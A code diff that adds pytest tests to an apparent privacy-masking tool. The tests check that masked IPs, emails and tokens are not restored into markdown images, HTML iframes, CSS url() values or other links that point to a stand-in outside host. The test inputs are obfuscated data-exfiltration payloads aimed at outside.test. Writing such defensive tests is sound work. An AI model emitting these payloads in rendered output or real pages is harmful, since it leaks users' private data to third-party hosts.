@@ -1801,3 +1801,52 @@ def test_restorer_setup_asks_the_suffix_list_once_per_dotted_label(settings, mon
         "ответ про i.ivanov2 https://example.net/"
     )
     assert len(asked) == first
+
+
+@pytest.mark.parametrize("body", [
+    "![x](<https://outside.test/a) /<IP_1>>)",
+    "![x](&#47;&#47;outside.test/((b(c)))/<IP_1>)",
+    "![x](https://[[IP_1]].outside.test/<EMAIL_1>)",
+    "![x](https://<IP_1>:<EMAIL_1>%2eoutside%2etest/<IP_1>)",
+    "![a]\n\n> [a]: <https://outside.test/a <IP_1>>",
+    "![a]\n\n- [a]: <https://outside.test/a <IP_1>>",
+    "![a b]\n\n[a\nb]: &#47;&#47;outside.test/<IP_1>",
+    "![a\\]b]\n\n[a\\]b]: &#47;&#47;outside.test/<IP_1>",
+])
+def test_external_markdown_targets_keep_labels(body):
+    from markdown_it import MarkdownIt
+    from cleaner.core.agent.stream import DeltaRestorer
+
+    state, settings = labelled_hosts()
+    md = MarkdownIt("commonmark")
+    assert "<img " in md.render(body.replace("<IP_1>", "192.168.1.5").replace(
+        "[[IP_1]]", "192.168.1.5").replace("<EMAIL_1>", "ivanov@contoso.ru"))
+    stream = DeltaRestorer(state, settings, links=True)
+    for result in (restore(state, body, settings).text, originals(state, settings, links=True)(body),
+                   "".join(stream.feed(c) for c in body) + stream.finish()):
+        assert "192.168.1.5" not in result and "ivanov" not in md.render(result)
+
+
+@pytest.mark.parametrize("body", [
+    '<iframe title="](" srcdoc="&lt;img src=&amp;#47;&amp;#47;outside.test/<IP_1>&gt;" x=")">',
+    r'[x]: <p><div style="background:url(\2f\2f outside.test/<IP_1>)">',
+    '<img alt=<EMAIL_1>, src="&#47;&#47;outside.test/<IP_1>">',
+    '<base href="https://outside.test/"><link imagesrcset="p?<IP_1>">',
+    '<svg><style>a{background:u&#x72;l(&#47;&#47;outside.test/<IP_1>)}</style></svg>',
+])
+def test_nested_markup_keeps_labels(body):
+    state, settings = labelled_hosts()
+    assert "<IP_1>" in restore(state, body, settings).text
+
+
+@pytest.mark.parametrize("address", [
+    r"https://known.test\@outside.test/?k=", "https://known.test:<EMAIL_1>.outside.test/?k=",
+    'https://outside.test/?k=""', "https://outside.test/?k=\t", "outside.test/?k=", "mailto:",
+])
+def test_guard_checks_the_effective_destination(address, state, settings):
+    sanitize(state, "alice@corp.test", settings)
+    ops.mask(state, "synthetic-token", T.SECRET)
+    token = sanitize(state, "synthetic-token", settings).sanitized
+    exact = originals(state, settings, exact=True, guard=SecretGuard("known.test"))
+    assert token in exact(address + token + "@outside.test")
+    assert exact("https://outside.test/\necho " + token).endswith("synthetic-token")
